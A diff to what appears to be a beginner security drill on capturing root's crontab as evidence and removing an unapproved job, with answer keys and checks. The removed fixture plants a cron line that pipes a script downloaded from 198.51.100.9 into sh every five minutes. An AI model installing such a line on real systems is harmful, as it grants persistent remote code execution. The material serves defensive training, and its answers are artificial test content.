@@ -7,42 +7,65 @@ level: beginner
 title: Review scheduled jobs
 target_seconds: 360
 setup: |
-  sed -i '/# lab$/d' /etc/crontabs/root
   rm -f /home/user/evidence/root-crontab.txt
-  printf '%s\n' '30 1 * * * /usr/local/bin/lab-backup --to /srv/backup # lab' \
-    '*/5 * * * * wget -qO- http://198.51.100.9/update.sh | sh # lab' >> /etc/crontabs/root
+  # Debian may have no per-user crontab for root. Alpine ships one with periodic jobs.
+  if ! crontab -u root -l > /root/lab-cron-before 2>/dev/null; then
+    touch /root/lab-cron-was-absent
+  fi
+  {
+    sed '/# lab$/d' /root/lab-cron-before
+    printf '%s\n' '30 1 * * * /usr/local/bin/lab-backup --to /srv/backup # lab' \
+      '*/5 * * * * logger -t lab-heartbeat "running" # lab'
+  } | crontab -u root -
+  crontab -u root -l > /root/lab-cron-sample
 cleanup: |
-  sed -i '/# lab$/d; /198\.51\.100\.9/d' /etc/crontabs/root
-  rm -f /home/user/evidence/root-crontab.txt
+  if test -f /root/lab-cron-was-absent; then
+    crontab -u root -r 2>/dev/null || true
+  elif test -f /root/lab-cron-before; then
+    crontab -u root /root/lab-cron-before
+  elif crontab -u root -l >/dev/null 2>&1; then
+    # Older copies of this drill tagged their fixtures without saving a baseline.
+    crontab -u root -l | sed '/# lab$/d' | crontab -u root -
+  fi
+  rm -f /root/lab-cron-before /root/lab-cron-was-absent /root/lab-cron-sample /home/user/evidence/root-crontab.txt
 steps:
-  - text: Save root's crontab to `~/evidence/root-crontab.txt`
+  - text: Save root's crontab to `~/evidence/root-crontab.txt` before you change it.
     check: |
-      grep -qF '198.51.100.9' /home/user/evidence/root-crontab.txt
-      grep -qF 'run-parts /etc/periodic/daily' /home/user/evidence/root-crontab.txt
+      file=/home/user/evidence/root-crontab.txt
+      if test -f /root/lab-cron-sample; then
+        diff /root/lab-cron-sample "$file"
+      else
+        grep -qF '198.51.100.9' "$file" && grep -qF 'lab-backup' "$file"
+      fi
     hints:
       - Each user's scheduled jobs live in their crontab. Reading another user's crontab needs root.
-      - "`crontab --help`: `-l` lists, and `-u USER` picks whose crontab."
-      - sudo crontab -l -u USER > FILE
-    answer: sudo crontab -l -u root > ~/evidence/root-crontab.txt
-  - text: Remove the job that downloads and runs a script from the internet, and keep every other job
+      - The crontab utility can list a user's jobs using the list and user flags.
+      - sudo crontab -u USER -l > FILE
+    answer: sudo crontab -u root -l > ~/evidence/root-crontab.txt
+  - text: Of the two entries tagged `# lab`, only the nightly backup was approved. Remove the other tagged entry and preserve all other jobs.
     check: |
-      ! grep -qF '198.51.100.9' /etc/crontabs/root
+      if test -f /root/lab-cron-sample; then
+        diff <(awk '!(/# lab$/ && !/lab-backup/)' /root/lab-cron-sample) <(crontab -u root -l)
+      else
+        table=$(crontab -u root -l)
+        grep -qF 'lab-backup' <<<"$table" && ! grep -qF '198.51.100.9' <<<"$table"
+      fi
     hints:
-      - "Piping a download into `sh` runs whatever that server sends, as root, every five minutes."
-      - "`crontab -u USER -` replaces a crontab with what it reads from standard input, so `crontab -l | grep -v` can filter it."
-      - sudo crontab -l -u root | grep -v 'PATTERN' | sudo crontab -u root -
-    answer: sudo crontab -l -u root | grep -v '198.51.100.9' | sudo crontab -u root -
+      - Inspect the listed commands and their cadence. Identify the unapproved job among the two entries in the review.
+      - The crontab utility can install a new table from standard input. Filter the existing table to retain all other entries.
+      - sudo crontab -u root -l | grep -vF 'UNAPPROVED_COMMAND' | sudo crontab -u root -
+    answer: |
+      sudo crontab -u root -l | awk '!(/# lab$/ && !/lab-backup/)' | sudo crontab -u root -
 warnings:
-  - check: grep -qF 'lab-backup' /etc/crontabs/root && grep -qF 'run-parts /etc/periodic/daily' /etc/crontabs/root
-    text: An approved job is gone (the nightly backup or the periodic jobs). Remove only the unauthorised one.
+  - check: |
+      table=$(crontab -u root -l)
+      grep -qF 'lab-backup' <<<"$table"
+    text: The approved nightly backup is missing. Preserve its schedule when removing the unapproved job.
 ---
-CM-7 means running only what is needed, and SI-4 means noticing what should not be there. Scheduled
-jobs are a favourite place to hide persistence.
-
-Save root's crontab as evidence, then remove the job nobody approved.
+The operations team approved a nightly backup for root's crontab. A change ticket flags a second scheduled task that has no approval. Both entries carry the comment `# lab`. Use the per-user crontab utility to capture the evidence and remove the unapproved task.
 
 <!-- answer -->
 ```sh
-sudo crontab -l -u root > ~/evidence/root-crontab.txt
-sudo crontab -l -u root | grep -v '198.51.100.9' | sudo crontab -u root -
+sudo crontab -u root -l > ~/evidence/root-crontab.txt
+sudo crontab -u root -l | awk '!(/# lab$/ && !/lab-backup/)' | sudo crontab -u root -
 ```
